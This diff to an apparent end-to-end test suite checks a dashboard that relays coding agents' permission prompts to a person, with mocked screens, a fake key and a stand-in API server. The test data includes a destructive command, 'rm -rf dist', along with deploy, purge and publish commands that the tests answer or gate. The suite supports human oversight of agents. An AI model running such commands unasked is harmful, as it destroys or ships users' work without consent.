+  // Where Open leads: all of what a Yes allows is on it, open. Where some is missing (its start is out
+  // of sight, or the agent cut it), its Yes is off, with its number key; its No stays. And an answer that
+  // isn't taken says so, over what it asks now. (Its screen here is made up, where one is given.)
+  {
+    const steps = (n) => Array.from({ length: n }, (_, i) => `echo step ${i + 1}`)
+    const claude = (cmd) => ['✻ Working', '', '─'.repeat(80), ' Bash command', '', ...cmd.map((l) => `   ${l}`), '', ' Do you want to proceed?', ' ❯ 1. Yes', '   2. Yes, always', '   3. No, and tell Claude what to do differently (esc)', ''].slice(-60).join('\r\n')
+    const codex = (cmd) => ['• I will do that', '', '  Would you like to run the following command?', '', ...cmd.map((l) => `  ${l}`), '', '› 1. Yes, proceed (y)', '  2. No, and tell Codex what to do differently (esc)', '', '  Press enter to confirm or esc to cancel'].join('\r\n')
+    const own = await launch(a, 'chat-card', 'ask npm run chat-card', 'Chat card')
+    await itemFor(a, own.paneId, (i) => i.qid)
+    for (const phone of [false, true]) {
+      const on = phone ? 'phone' : 'computer'
+      let fake = null
+      let gone = false // its real screen again as the answer goes
+      const sent = []
+      const v = await page(b, a.url, { phone, mode: phone ? 'dark' : 'light', theme: 'sky', before: async (cx) => {
+        await noServiceWorker(cx)
+        await cx.route(/\/api\/agents\/[^/]+\/screen\?lines=60$/, (r) => (fake ? r.fulfill({ json: { ansi: fake } }) : r.continue()))
+        await cx.route(/\/api\/panes\/[^/]+\/input$/, (r) => { sent.push(r.request().postDataJSON().steps); if (gone) fake = null; return fake ? r.fulfill({ json: { ok: true } }) : r.continue() })
+      } })
+      await listening(v.p, 'bridge-open-agent')
+      await v.p.evaluate((id) => window.dispatchEvent(new CustomEvent('bridge-open-agent', { detail: { paneId: id } })), own.paneId)
+      const card = v.p.locator('.blocked-card:visible').first()
+      await card.locator('.q-opt').first().waitFor({ timeout: 20000 })
+      const shows = async (screen, words) => {
+        fake = screen
+        await until(async () => (await card.innerText().catch(() => '')).includes(words), 6000, 150)
+        return card.evaluate((c) => ({ text: c.querySelector('.q-context pre')?.textContent || '', more: /Show all/.test(c.innerText), says: /Open in Terminal to answer/.test(c.innerText), on: [...c.querySelectorAll('.q-opt')].filter((o) => !o.disabled).map((o) => o.querySelector('b').textContent.slice(0, 3)).join() }))
+      }
+      // (A phone has no keys: its answers are tapped.)
+      const pick = async (n) => { const was = sent.length; if (phone) await card.locator('.q-opt').nth(n - 1).click({ force: true, timeout: 3000 }).catch(() => {}); else { await v.p.evaluate(() => document.activeElement?.blur?.()); await v.p.keyboard.press(String(n)) } await v.p.waitForTimeout(900); return sent.slice(was).flat().flatMap((s) => s.keys || []).join() }
+      const long = [...steps(16), 'npm run the-last-line']
+      const whole = await shows(claude(long), 'step 16')
+      ok(await v.p.locator('.console .keybar').count() === 0, `${on}: no raw keys under its question: its answers are the card's`)
+      ok(long.every((l) => whole.text.includes(l)) && !whole.more && !whole.says && whole.on === 'Yes,Yes,No,', `${on}: a command of 17 lines, all of them on the agent's own card, over its answers`, whole)
+      await shot(v.p, `${tag}needs-you-chat-whole-${phone ? 'phone' : 'desktop'}`)
+      const cx = await shows(codex(['$ npm run codex-line']), 'Codex')
+      ok(cx.text.trim() === '$ npm run codex-line' && cx.on === 'Yes,No,', `${on}: Codex's, one line, on its card too`, cx)
+      for (const [name, screen, words] of [['one the agent cut', claude(['npm run first', '… +12 lines (ctrl+o to expand)']), '+12 lines'], ['one whose start is out of sight', claude([...steps(70), 'npm run the-end']), 'the-end']]) {
+        const off = await shows(screen, words)
+        ok(off.says && off.on === 'No,' && off.text.includes(words), `${on}: ${name}: only its No is on, and it says to answer in the Terminal`, off)
+        if (words === 'the-end') await shot(v.p, `${tag}needs-you-chat-off-${phone ? 'phone' : 'desktop'}`)
+        const yes = [await pick(1), await pick(2)].join('')
+        ok(yes === '' && (await pick(3)) === '3', `${on}: ${name}: a Yes does nothing there, and its No is sent`, { yes, sent })
+      }
+      // Pressed on one it has moved on from.
+      const steps0 = answers(a).length
+      await shows(claude(['npm run gone-by']), 'gone-by')
+      gone = true
+      await card.locator('.q-opt').first().click({ timeout: 3000 }).catch(() => {})
+      const now = await until(async () => { const x = await card.innerText().catch(() => ''); return /It isn't asking that any more\./.test(x) && /npm run chat-card/.test(x) && x }, 6000, 150)
+      ok(!!now && answers(a).length === steps0, `${on}: an answer to a question it has moved on from: the card says so, over what it asks now, and nothing is typed`, { card: await card.innerText().catch(() => ''), typed: answers(a).length - steps0 })
+      ok(await card.locator('.qcard').evaluate((c) => c.scrollTop === 0 && !!c.querySelector('.q-context pre') && c.querySelector('.q-context pre').getBoundingClientRect().top >= c.getBoundingClientRect().top - 1), `${on}: with the new one's command in sight, not where the last one was scrolled to`)
+      await shot(v.p, `${tag}needs-you-chat-moved-${phone ? 'phone' : 'desktop'}`)
+      ok(v.errors.length === 0, `${on}: no page errors there`, v.errors)
+      await v.ctx.close()
+    }
+    const tab = (await a.api('/fleet')).tabs.find((t) => t.panes.some((x) => x.paneId === own.paneId)).tabId
+    await a.api(`/tabs/${encodeURIComponent(tab)}/close`, {})
+    await until(async () => !(await a.api('/needs-you')).items.some((i) => i.paneId === own.paneId), 10000, 200)
+  }
+
+  // ---------- Yes to all is for the ones it asked about ----------
+  // Each by its question. One that comes up while it asks, or one that has moved on, and it asks again.
+  // A cloud agent isn't among them.
+  {
+    const one = (n, about, more = {}) => ({ id: `w8:p${n}@1`, paneId: `w8:p${n}`, seq: 1, type: 'permission', text: 'Do you want to proceed?', about, whole: about, qid: `q-${about}`, answers: [{ n: '1', title: 'Yes' }, { n: '3', title: 'No' }], machine: null, device: 'Studio', online: true, since: new Date(Date.now() - n * 60000).toISOString(), agent: { title: `Task ${n}`, kind: 'claude', kindLabel: 'Claude Code', project: 'shop' }, ...more })
+    const cloud = { ...one(9, 'Rewrite the importer'), qid: undefined, answers: [{ n: 'approve', title: 'Approve' }], agent: { title: 'Cloud task', kind: 'claude', kindLabel: 'Claude Code', cloud: 'Claude' } }
+    let items = [one(1, 'npm test'), one(2, 'npm run lint'), cloud]
+    const got = []
+    const v = await page(b, a.url, { mode: 'light', theme: 'sky', before: async (cx) => {
+      await noServiceWorker(cx)
+      await cx.route(/\/api\/needs-you(\?|$)/, (r) => r.fulfill({ json: { items, devices: [{ id: null, name: 'Studio', online: true }] } }))
+      await cx.route(/\/api\/needs-you\/answer$/, (r) => { got.push(r.request().postDataJSON().qid); return r.fulfill({ json: { ok: true, answered: 'Yes' } }) })
+      await cx.route(/\/api\/cloud\/agents\/[^/]+\/approve$/, (r) => { got.push('cloud'); return r.fulfill({ json: { ok: true } }) })
+    } })
+    await v.p.locator('.top-right .needs-chip').click({ timeout: 20000 })
+    const pn = v.p.locator('.ny-panel')
+    const bar = pn.locator('.ny-batch')
+    await bar.locator('button', { hasText: 'Yes to all' }).click({ timeout: 10000 })
+    ok(!!(await until(async () => /Answer Yes to these 2\?/.test(await bar.innerText()), 5000, 100)), "Yes to all: a cloud agent's isn't counted in it", await bar.innerText())
+    items = [one(1, 'npm run deploy'), one(2, 'npm run lint'), one(3, 'npm run seed'), cloud]
+    const again = await until(async () => /3 ask for permission/.test(await bar.innerText()) && /has changed/.test(await pn.innerText()), 15000, 200)
+    ok(!!again && got.length === 0, 'one moved on and another came up while it asked: it asks again, with nothing answered', { bar: await bar.innerText(), got })
+    await shot(v.p, `${tag}needs-you-batch-changed`)
+    await bar.locator('button', { hasText: 'Yes to all' }).click()
+    ok(!!(await until(async () => /Answer Yes to these 3\?/.test(await bar.innerText()), 5000, 100)), 'and says how many there are now', await bar.innerText())
+    await bar.locator('button', { hasText: 'Yes to all' }).click()
+    ok(!!(await until(() => got.length === 3, 8000, 100)) && [...got].sort().join() === 'q-npm run deploy,q-npm run lint,q-npm run seed', 'then answers those, each by its question', got)
+    ok(v.errors.length === 0, 'no page errors there', v.errors)
     await v.ctx.close()
   }
 
@@ -360,7 +647,7 @@ try {
   await focused.waitFor({ timeout: 20000 }).catch(() => {})
   ok(/rm -rf dist/.test(await focused.innerText().catch(() => '')), "a phone notification's link opens the inbox at its agent", await n.p.locator('.ny-panel').innerText().catch(() => ''))
   await shot(n.p, `${tag}needs-you-phone-notification`)
-  await focused.locator('.ny-acts button', { hasText: /^No$/ }).click()
+  await press(focused.locator('.ny-acts button', { hasText: /^No$/ }))
   ok(!!(await until(() => answers(a).some((x) => x.command === 'rm -rf dist' && x.key === '3'), 15000)), 'and No answers it from there', answers(a))
   await n.ctx.close()
   ok(mine?.machine === null, 'that agent is the sending computer\'s own')
@@ -426,11 +713,60 @@ try {
   ok(/npm run purge/.test(await purgeCard.innerText()) && await purgeCard.locator('button', { hasText: /^No$/ }).isVisible() && /old-site/.test(await quietPanel.locator('.ny-qgroup h4').first().innerText()), 'unfolded, under its project; opened, its card, to answer as ever', await quietPanel.locator('.ny-quiet').innerText())
   await quietPanel.locator('.ny-quiet').evaluate((e) => e.scrollIntoView({ block: 'start' }))
   await shot(s2.p, `${tag}needs-you-quiet-desktop`)
-  await purgeCard.locator('button', { hasText: /^No$/ }).click()
+  await press(purgeCard.locator('button', { hasText: /^No$/ }))
   ok(!!(await until(() => answers(a).some((x) => x.command === 'npm run purge' && x.key === '3'), 15000)), 'and No answers it on Studio', answers(a))
   ok(s2.errors.length === 0, 'quiet: no page errors', s2.errors)
   await s2.ctx.close()
   await a.api('/needs-you/answer', { paneId: nine.paneId, seq: ledger.seq, qid: ledger.qid, n: '3' })
+
+  // ---------- a cloud agent's own page ----------
+  // The server itself, against a stand-in for Claude's API: all of the call it waits on, shown over
+  // Allow, which is for that call only.
+  {
+    const now = new Date().toISOString(), allowed = []
+    let calls = [{ id: 'use_1', type: 'agent.tool_use', name: 'bash', input: { command: 'npm ci\nnpm run build\nnpm run deploy -- --target staging' }, processed_at: now }]
+    const session = () => ({ id: 's1', title: 'Fix the importer', status: 'idle', created_at: now, updated_at: now, resources: [{ type: 'github_repository', url: 'https://github.com/acme/shop' }] })
+    const srv = http.createServer((req, res) => {
+      let body = ''
+      req.on('data', (d) => { body += d })
+      req.on('end', () => {
+        const u = new URL(req.url, 'http://x')
+        if (req.method === 'POST') allowed.push(...(JSON.parse(body).events || []).map((e) => `${e.type} ${e.tool_use_id}`))
+        const out = req.method === 'POST' ? {} : /events$/.test(u.pathname) ? { data: u.searchParams.get('types[]') ? [{ id: 'i1', type: 'session.status_idle', stop_reason: { type: 'requires_action', event_ids: [calls.at(-1).id] } }] : calls } : /sessions$/.test(u.pathname) ? { data: [session()] } : session()
+        res.writeHead(200, { 'content-type': 'application/json' }).end(JSON.stringify(out))
+      })
+    })
+    await new Promise((go) => srv.listen(0, '127.0.0.1', go))
+    try {
+      const k = await startKit('needs-you-cloud', { env: ({ data }) => {
+        fs.writeFileSync(path.join(data, 'cloud-keys.json'), JSON.stringify({ claude: 'made-up-key' }))
+        fs.writeFileSync(path.join(data, 'cloud-agents.json'), JSON.stringify({ agents: [{ provider: 'claude', id: 's1', title: 'Fix the importer', repo: 'acme/shop', status: 'working', createdAt: now, seq: 1 }] }))
+        return { BRIDGE_CLOUD_BASE_CLAUDE: `http://127.0.0.1:${srv.address().port}` }
+      } })
+      kits.push(k)
+      await k.api('/setup', { name: 'Tester' })
+      const at = await until(async () => (await k.api('/needs-you')).items.find((i) => i.agent.cloud && i.type === 'permission' && i.whole), 30000, 500)
+      ok(at?.whole === 'bash\nnpm ci\nnpm run build\nnpm run deploy -- --target staging' && at.answers[0].title === 'Allow', 'a cloud agent that waits for an Allow: in the inbox with all of what it would run', at)
+      for (const phone of [false, true]) {
+        const v = await page(b, k.url, { phone, mode: phone ? 'dark' : 'light', theme: 'sky' })
+        await v.p.evaluate((paneId) => window.dispatchEvent(new CustomEvent('bridge-open-agent', { detail: { paneId, view: 'chat' } })), at.paneId)
+        const shows = v.p.locator('.cloud-allows')
+        await shows.waitFor({ timeout: 20000 })
+        ok(/npm run deploy -- --target staging/.test(await shows.innerText()) && await v.p.locator('.cloud-ask button', { hasText: 'Allow' }).isVisible(), `${phone ? 'phone' : 'computer'}: its own page shows all of it over Allow`, await shows.innerText())
+        await shot(v.p, `${tag}needs-you-cloud-${phone ? 'phone' : 'desktop'}`)
+        if (phone) {
+          // It asks for something else as Allow is pressed: nothing is allowed, and the new one shows.
+          calls = [...calls, { id: 'use_2', type: 'agent.tool_use', name: 'bash', input: { command: 'npm publish' }, processed_at: now }]
+          await press(v.p.locator('.cloud-ask button', { hasText: 'Allow' }))
+          ok(!!(await until(async () => /npm publish/.test(await shows.innerText().catch(() => '')), 15000, 200)) && !allowed.length, 'an Allow pressed as it came to ask something else allows nothing, and shows what it asks now', { allowed, shows: await shows.innerText().catch(() => null) })
+          await press(v.p.locator('.cloud-ask button', { hasText: 'Allow' }))
+          ok(!!(await until(() => allowed.length === 1, 8000, 100)) && allowed[0] === 'user.tool_confirmation use_2', 'and pressed under that, allows that', allowed)
+        }
+        ok(v.errors.length === 0 || (phone && v.errors.every((e) => /409/.test(e))), `${phone ? 'phone' : 'computer'}: no page errors there`, v.errors)
+        await v.ctx.close()
+      }
+    } finally { srv.closeAllConnections?.(); srv.close() }
+  }
 } catch (e) {
   ok(false, `crashed: ${e.stack}`)
 } finally {
